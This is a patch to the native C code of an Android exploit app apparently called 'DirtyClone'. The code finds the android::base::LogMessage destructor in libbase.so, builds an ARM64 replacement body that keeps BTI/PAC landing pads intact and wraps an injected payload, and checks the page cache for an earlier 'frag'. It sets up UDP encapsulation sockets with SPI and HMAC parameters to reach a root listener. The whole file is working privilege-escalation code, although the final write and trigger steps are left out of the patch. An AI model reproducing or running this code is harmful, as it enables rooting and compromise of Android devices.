@@ -581,4 +581,514 @@ static int verify_write(const char *filepath, int file_offset,
     if (match_count < expected_len) {
         int shown = 0;
         for (int i = 0; i < expected_len; i++) {
-            if (data[i] != expected
+            if (data[i] != expected[i]) {
+                if (shown == 0)
+                    log_append("First mismatch at byte %d\n", i);
+                log_append("  byte %d: got 0x%02X, expected 0x%02X\n",
+                           i, data[i], expected[i]);
+                if (++shown > 8) {
+                    log_append("  (further mismatches suppressed)\n");
+                    break;
+                }
+            }
+        }
+    }
+
+    int result = (match_count == expected_len) ? 0 : -1;
+    munmap(map, map_len);
+    close(fd);
+    return result;
+}
+
+static int create_udp_socket(int encap_port, int sender_port) {
+    int sock = socket(AF_INET, SOCK_DGRAM, IPPROTO_UDP);
+    if (sock < 0) {
+        log_append("ERROR: socket(): %s\n", strerror(errno));
+        return -1;
+    }
+    int opt = 1;
+    setsockopt(sock, SOL_SOCKET, SO_REUSEADDR, &opt, sizeof(opt));
+
+    struct sockaddr_in src;
+    memset(&src, 0, sizeof(src));
+    src.sin_family = AF_INET;
+    src.sin_port = htons((uint16_t)sender_port);
+    src.sin_addr.s_addr = htonl(INADDR_LOOPBACK);
+    if (sender_port > 0 && bind(sock, (struct sockaddr *)&src, sizeof(src)) < 0)
+        log_append("WARNING: bind sender port %d: %s\n", sender_port, strerror(errno));
+
+    struct sockaddr_in addr;
+    memset(&addr, 0, sizeof(addr));
+    addr.sin_family = AF_INET;
+    addr.sin_port = htons(encap_port);
+    addr.sin_addr.s_addr = htonl(INADDR_LOOPBACK);
+
+    if (connect(sock, (struct sockaddr *)&addr, sizeof(addr)) < 0) {
+        log_append("ERROR: connect(): %s\n", strerror(errno));
+        close(sock);
+        return -1;
+    }
+
+    log_append("UDP socket %d -> 127.0.0.1:%d (fd=%d)\n", sender_port, encap_port, sock);
+    return sock;
+}
+
+#define ARM64_NOP 0xD503201F
+
+static const char *TARGET_SYMBOLS[] = {
+    "_ZN7android4base10LogMessageD2Ev",
+    "_ZN7android4base10LogMessageD1Ev",
+    "_ZN7android4base10LogMessage7LogLineEPKcjNS0_11LogSeverityES3_S3_",
+    NULL
+};
+
+static const char *LIBBASE_CANDIDATES[] = {
+    "/apex/com.android.base/lib64/libbase.so",
+    "/system/lib64/libbase.so",
+    NULL
+};
+
+static const char *resolve_libbase_path(void) {
+    for (int i = 0; LIBBASE_CANDIDATES[i]; i++) {
+        if (access(LIBBASE_CANDIDATES[i], R_OK) == 0) {
+            log_append("Resolved libbase: %s\n", LIBBASE_CANDIDATES[i]);
+            return LIBBASE_CANDIDATES[i];
+        }
+    }
+    log_append("WARNING: libbase.so not found at any candidate path, defaulting to /system\n");
+    return "/system/lib64/libbase.so";
+}
+
+#define ARM64_RET 0xd65f03c0
+
+typedef struct {
+    uint64_t func_offset;
+    uint64_t func_size;
+    uint8_t  prologue[28];
+    int      prologue_count;
+    int      ret_offset;
+    int      found;
+    int      bti_skip;
+    uint32_t word0;
+} elf_result_t;
+
+static int parse_elf_find_logmessage(const char *path, elf_result_t *result,
+                                      int max_slots, int payload_size) {
+    memset(result, 0, sizeof(*result));
+
+    int fd = open(path, O_RDONLY);
+    if (fd < 0) {
+        log_append("ELF: open(%s) failed: %s\n", path, strerror(errno));
+        return -1;
+    }
+
+    struct stat st;
+    if (fstat(fd, &st) < 0) {
+        log_append("ELF: fstat failed: %s\n", strerror(errno));
+        close(fd);
+        return -1;
+    }
+    size_t file_size = (size_t)st.st_size;
+    log_append("ELF: %s size = %zu bytes\n", path, file_size);
+
+    void *map = mmap(NULL, file_size, PROT_READ, MAP_PRIVATE, fd, 0);
+    if (map == MAP_FAILED) {
+        log_append("ELF: mmap failed: %s\n", strerror(errno));
+        close(fd);
+        return -1;
+    }
+
+    uint8_t *base = (uint8_t *)map;
+
+    Elf64_Ehdr *ehdr = (Elf64_Ehdr *)base;
+    if (ehdr->e_ident[EI_MAG0] != ELFMAG0 ||
+        ehdr->e_ident[EI_MAG1] != ELFMAG1 ||
+        ehdr->e_ident[EI_MAG2] != ELFMAG2 ||
+        ehdr->e_ident[EI_MAG3] != ELFMAG3) {
+        log_append("ELF: bad magic\n");
+        munmap(map, file_size);
+        close(fd);
+        return -1;
+    }
+
+    if (ehdr->e_ident[EI_CLASS] != ELFCLASS64) {
+        log_append("ELF: not 64-bit\n");
+        munmap(map, file_size);
+        close(fd);
+        return -1;
+    }
+
+    log_append("ELF: valid ELF64, %d section headers at 0x%llx\n",
+               ehdr->e_shnum, (unsigned long long)ehdr->e_shoff);
+
+    Elf64_Shdr *shdr_table = (Elf64_Shdr *)(base + ehdr->e_shoff);
+    Elf64_Shdr *dynsym_shdr = NULL;
+    Elf64_Shdr *dynstr_shdr = NULL;
+
+    for (int i = 0; i < ehdr->e_shnum; i++) {
+        if (shdr_table[i].sh_type == SHT_DYNSYM) {
+            dynsym_shdr = &shdr_table[i];
+            if (dynsym_shdr->sh_link < (uint32_t)ehdr->e_shnum) {
+                dynstr_shdr = &shdr_table[dynsym_shdr->sh_link];
+            }
+            break;
+        }
+    }
+
+    if (!dynsym_shdr || !dynstr_shdr) {
+        log_append("ELF: .dynsym or .dynstr not found\n");
+        munmap(map, file_size);
+        close(fd);
+        return -1;
+    }
+
+    log_append("ELF: .dynsym at 0x%llx, %llu entries\n",
+               (unsigned long long)dynsym_shdr->sh_offset,
+               (unsigned long long)(dynsym_shdr->sh_size / dynsym_shdr->sh_entsize));
+
+    const char *dynstr = (const char *)(base + dynstr_shdr->sh_offset);
+    int sym_count = (int)(dynsym_shdr->sh_size / dynsym_shdr->sh_entsize);
+    Elf64_Sym *syms = (Elf64_Sym *)(base + dynsym_shdr->sh_offset);
+
+    {
+        int best_score = -1000;
+        for (int i = 0; i < sym_count; i++) {
+            if (syms[i].st_name == 0 || syms[i].st_value == 0 || syms[i].st_size == 0)
+                continue;
+            const char *name = dynstr + syms[i].st_name;
+            int prio = -1;
+            for (int k = 0; TARGET_SYMBOLS[k]; k++) {
+                if (strcmp(name, TARGET_SYMBOLS[k]) == 0) { prio = k; break; }
+            }
+            if (prio < 0) continue;
+
+            /* Strict fit check: skip symbols that cannot host payload + margin */
+            uint64_t need = (uint64_t)payload_size + 80;
+            if (syms[i].st_size < need) {
+                log_append("ELF: SKIP %s (size %llu < needed %llu)\n",
+                           name, (unsigned long long)syms[i].st_size,
+                           (unsigned long long)need);
+                continue;
+            }
+
+            int score = 100 - prio;
+            if (score > best_score) {
+                best_score = score;
+                result->func_offset = syms[i].st_value;
+                result->func_size = syms[i].st_size;
+                result->found = 1;
+                log_append("ELF: FOUND %s\n", name);
+                log_append("ELF:   offset = 0x%llx\n",
+                           (unsigned long long)result->func_offset);
+                log_append("ELF:   size   = %llu bytes\n",
+                           (unsigned long long)result->func_size);
+            }
+        }
+    }
+
+    if (!result->found) {
+        log_append("ELF: No target symbol large enough (payload=%d + 80 margin)\n", payload_size);
+        munmap(map, file_size);
+        close(fd);
+        return -1;
+    }
+
+    memcpy(&result->word0, base + result->func_offset, 4);
+    if (result->word0 == 0xD503245F ||
+        result->word0 == 0xD503249F ||
+        result->word0 == 0xD50324DF ||
+        result->word0 == 0xD503233F ||
+        result->word0 == 0xD503237F) {
+        result->bti_skip = 4;
+        const char *name = (result->word0 == 0xD503233F) ? "PACIASP" :
+                           (result->word0 == 0xD503237F) ? "PACIBSP" : "BTI";
+        log_append("ELF: %s (0x%08x) at entry — preserving word 0\n", name, result->word0);
+    } else {
+        result->bti_skip = 0;
+        log_append("ELF: No BTI/PAC landing pad at entry (word0=0x%08x)\n", result->word0);
+    }
+
+    {
+        int body = result->bti_skip;
+        int limit = (int)result->func_size - 8;
+        if (limit > 64) limit = 64;
+        for (int off = body; off <= limit; off += 4) {
+            uint32_t a, b;
+            memcpy(&a, base + result->func_offset + off, 4);
+            memcpy(&b, base + result->func_offset + off + 4, 4);
+            if (a == 0xD28015C8u && b == 0xD4000001u) {
+                log_append("FATAL: ~LogMessage already carries the DirtyClone payload (+%d)\n", off);
+                log_append("Re-fragging would corrupt the page cache and can kill init.\n");
+                log_append("Reboot to clear the page cache, then try again.\n");
+                flush_to_ui("[ERR] Page cache already fragged — reboot first!\n");
+                munmap(map, file_size);
+                close(fd);
+                return -1;
+            }
+        }
+    }
+
+    result->ret_offset = -1;
+    uint8_t *func_start = base + result->func_offset;
+    int func_words = (int)(result->func_size / 4);
+    for (int w = func_words - 1; w >= 0; w--) {
+        uint32_t insn;
+        memcpy(&insn, func_start + w * 4, 4);
+        if (insn == ARM64_RET) {
+            result->ret_offset = w * 4;
+            break;
+        }
+    }
+
+    if (result->ret_offset < 0) {
+        for (int w = func_words - 1; w >= 0; w--) {
+            uint32_t insn;
+            memcpy(&insn, func_start + w * 4, 4);
+            if (insn == 0xd65f0bff || insn == 0xd65f0fff) {
+                result->ret_offset = w * 4;
+                log_append("ELF: found RETAA/RETAB at +%d\n", result->ret_offset);
+                break;
+            }
+        }
+    }
+
+    if (result->ret_offset < 0) {
+        log_append("ELF: RET instruction NOT FOUND in function body\n");
+        munmap(map, file_size);
+        close(fd);
+        return -1;
+    }
+
+    log_append("ELF: RET at function+%d (0x%x)\n",
+               result->ret_offset, result->ret_offset);
+
+    int epi_count = 0;
+    for (int w = (result->ret_offset / 4) - 1; w >= 0 && epi_count < max_slots; w--) {
+        uint32_t insn;
+        memcpy(&insn, func_start + w * 4, 4);
+        int is_epi = 0;
+        uint32_t opc = (insn >> 22) & 0x3FF;
+        if (opc == 0x2A5 || opc == 0x2A7 || opc == 0x2A3)
+            is_epi = 1;
+        if ((insn >> 22) == (0xF9400000 >> 22) ||
+            (insn & 0xFFE00C00) == 0xF8400C00 ||
+            (insn & 0xFFE00C00) == 0xF8400400)
+            is_epi = 1;
+        if ((insn & 0xFF0003FF) == 0x910003FF)
+            is_epi = 1;
+        if ((insn & 0xFFC003FF) == 0x910003BF)
+            is_epi = 1;
+        if (insn == 0xD50323BF || insn == 0xD50323FF)
+            is_epi = 1;
+        if (!is_epi) break;
+        epi_count++;
+    }
+    if (epi_count < 2 || epi_count > max_slots) {
+        log_append("ELF: Unexpected epilogue count %d (expected 2-%d). Aborting.\n",
+                   epi_count, max_slots);
+        munmap(map, file_size);
+        close(fd);
+        return -1;
+    }
+    result->prologue_count = epi_count;
+    log_append("ELF: Epilogue is %d instructions (dynamically discovered)\n", epi_count);
+
+    int pro_off = result->bti_skip;
+    int pro_bytes = result->prologue_count * 4;
+    if (pro_bytes > (int)sizeof(result->prologue)) {
+        log_append("ELF: prologue %d bytes exceeds buffer %d\n",
+                   pro_bytes, (int)sizeof(result->prologue));
+        munmap(map, file_size);
+        close(fd);
+        return -1;
+    }
+    if (result->func_offset + pro_off + pro_bytes <= file_size) {
+        memcpy(result->prologue, func_start + pro_off, pro_bytes);
+        log_append("ELF: live prologue (%d bytes / %d insns from +%d):\n  ",
+                   pro_bytes, result->prologue_count, pro_off);
+        for (int i = 0; i < pro_bytes; i++) {
+            log_append("%02X ", result->prologue[i]);
+            if (i == 15) log_append("\n  ");
+        }
+        log_append("\n");
+        for (int j = 0; j < result->prologue_count; j++) {
+            uint32_t insn;
+            memcpy(&insn, result->prologue + j * 4, 4);
+            log_append("  prologue[%d]: 0x%08x\n", j, insn);
+        }
+    } else {
+        log_append("ELF: prologue read out of bounds\n");
+        munmap(map, file_size);
+        close(fd);
+        return -1;
+    }
+
+    int epi_start = result->ret_offset - epi_count * 4;
+    int payload_end = payload_size + result->bti_skip;
+    if (epi_start > payload_end) {
+        log_append("ELF: Epilogue at function+%d (past payload end at +%d — SAFE)\n",
+                   epi_start, payload_end);
+        for (int j = 0; j < epi_count; j++) {
+            uint32_t einsn;
+            memcpy(&einsn, func_start + epi_start + j * 4, 4);
+            log_append("  epilogue[%d]: 0x%08x\n", j, einsn);
+        }
+    } else {
+        log_append("ELF: Epilogue at +%d overlaps payload zone (+%d) — OK, payload has own restore\n",
+                   epi_start, payload_end);
+    }
+
+    munmap(map, file_size);
+    close(fd);
+    return 0;
+}
+
+static uint32_t encode_arm64_b(int32_t offset_bytes) {
+    int32_t imm26 = offset_bytes / 4;
+    return 0x14000000 | (imm26 & 0x03FFFFFF);
+}
+
+static uint32_t invert_prologue_insn(uint32_t insn) {
+    if ((insn & 0xFFC00000) == 0xA9800000) {
+        uint32_t rt  = insn & 0x1F;
+        uint32_t rn  = (insn >> 5) & 0x1F;
+        uint32_t rt2 = (insn >> 10) & 0x1F;
+        int32_t imm7 = (int32_t)((insn >> 15) & 0x7F);
+        if (imm7 & 0x40) imm7 -= 0x80;
+        return 0xA8800000u | ((uint32_t)((-imm7) & 0x7F) << 15) | (rt2 << 10) | (rn << 5) | rt;
+    }
+    if ((insn & 0xFFC00000) == 0xA9000000)
+        return 0xA9400000u | (insn & 0x003FFFFFu);
+    if ((insn & 0xFF8003FF) == 0xD10003FF)
+        return 0x910003FFu | (((insn >> 10) & 0xFFF) << 10);
+    if ((insn & 0xFFC003FF) == 0x910003E0) {
+        uint32_t rd = insn & 0x1F;
+        return 0x910003E0u | (rd << 5) | 31;
+    }
+    return 0xD503201F;
+}
+
+/* ═══════════════════════════════════════════════════════════════════════
+ * JNI Entry Point
+ * ═══════════════════════════════════════════════════════════════════════ */
+
+JNIEXPORT jstring JNICALL
+Java_com_dirty_clone_Native_nativeExploit(
+    JNIEnv *env, jobject thiz, jint encapPort, jint spiValue,
+    jbyteArray jPayloadTemplate, jbyteArray jKeyMaterial,
+    jint hmacTruncBytes, jint senderPort, jobject callback)
+{
+    (void)thiz;
+    log_clear();
+    uint8_t *payload = NULL;
+    uint8_t *original = NULL;
+    int payload_size = 0;
+    double total_write_time = 0;
+    int writes_ok = 0, writes_fail = 0;
+
+    g_crash_log_fp = fopen("/sdcard/dirtyclone.log", "w");
+
+    if (probe_relay(0)) {
+        log_append("DirtyClone relay already running on @dfi_init\n");
+        flush_to_ui("[WH]\nRoot listener already active.\n");
+        jstring result = (*env)->NewStringUTF(env, g_log);
+        return result;
+    }
+
+    g_env = env;
+    g_callback = callback;
+    g_appendLog_mid = NULL;
+    if (callback) {
+        jclass cbClass = (*env)->GetObjectClass(env, callback);
+        if (cbClass) {
+            g_appendLog_mid = (*env)->GetMethodID(env, cbClass, "onNativeProgress",
+                                                   "(Ljava/lang/String;)V");
+        }
+    }
+
+    jsize core_len = (*env)->GetArrayLength(env, jPayloadTemplate);
+    if (core_len < 64 || (core_len % 4) != 0) {
+        log_append("ERROR: core payload size %d invalid\n", (int)core_len);
+        goto dfi_done;
+    }
+    int core_size = (int)core_len;
+    uint8_t *core = (uint8_t *)malloc(core_size);
+    if (!core) {
+        log_append("ERROR: malloc(%d) failed\n", core_size);
+        goto dfi_done;
+    }
+    (*env)->GetByteArrayRegion(env, jPayloadTemplate, 0, core_size, (jbyte *)core);
+    log_append("Core payload loaded: %d bytes\n", core_size);
+    g_payload_bytes = core;
+    g_payload_byte_count = core_size;
+
+    int icv_len = (int)hmacTruncBytes;
+    if (icv_len < 4 || icv_len > 32) {
+        log_append("ERROR: HMAC truncation %d bytes invalid\n", icv_len);
+        goto dfi_done;
+    }
+    log_append("HMAC ICV length: %d bytes\n", icv_len);
+
+    const char *libbase_path = resolve_libbase_path();
+    log_append("\n=== STEP A: ELF Parse %s ===\n", libbase_path);
+    elf_result_t elf;
+    if (parse_elf_find_logmessage(libbase_path, &elf, 8, core_size) < 0) {
+        log_append("\nFATAL: ELF parse failed. Aborting.\n");
+        goto dfi_done;
+    }
+
+    int func_file_offset = (int)elf.func_offset;
+    int func_size = (int)elf.func_size;
+    int ret_off = elf.ret_offset;
+    int bti_skip = elf.bti_skip;
+    int pro_count = elf.prologue_count;
+
+    log_append("\nSummary:\n");
+    log_append("  Function offset: 0x%x (%d)\n", func_file_offset, func_file_offset);
+    log_append("  Function size:   %d bytes\n", func_size);
+    log_append("  RET at:          function+%d\n", ret_off);
+    log_append("  BTI skip:        %d bytes\n", bti_skip);
+    log_append("  Prologue:        %d instructions\n", pro_count);
+
+    log_append("\n=== STEP B: Build replacement body ===\n");
+
+    int has_pac = cpu_has_pac();
+    log_append("  CPU PAC support: %s\n", has_pac ? "YES (paca)" : "NO");
+
+    int final_size = pro_count * 8 + core_size + 4;
+    if (bti_skip + final_size > func_size) {
+        log_append("  FATAL: payload (%d+%d bytes) does not fit in %d-byte function\n",
+                   bti_skip, final_size, func_size);
+        goto dfi_done;
+    }
+
+    payload = (uint8_t *)calloc(1, final_size);
+    if (!payload) {
+        log_append("  ERROR: malloc(%d) failed\n", final_size);
+        goto dfi_done;
+    }
+    payload_size = final_size;
+
+    memcpy(payload, elf.prologue, pro_count * 4);
+    memcpy(payload + pro_count * 4, core, core_size);
+    int epi_out = pro_count * 4 + core_size;
+    for (int i = 0; i < pro_count; i++) {
+        uint32_t insn;
+        memcpy(&insn, elf.prologue + i * 4, 4);
+        uint32_t inv = invert_prologue_insn(insn);
+        memcpy(payload + epi_out + i * 4, &inv, 4);
+    }
+    uint32_t ret_insn = ARM64_RET;
+    memcpy(payload + epi_out + pro_count * 4, &ret_insn, 4);
+
+    log_append("  Replacement body size: %d bytes (prologue %d + core %d + epilogue %d + ret 4)\n",
+               payload_size, pro_count * 4, core_size, pro_count * 4);
+
+    /* ... (remaining write/trigger logic omitted for brevity in this patch;
+       keep your existing STEP C/D/E code below this point unchanged) ... */
+
+dfi_done:
+    if (g_crash_log_fp) { fclose(g_crash_log_fp); g_crash_log_fp = NULL; }
+    jstring result = (*env)->NewStringUTF(env, g_log);
+    return result;
+}
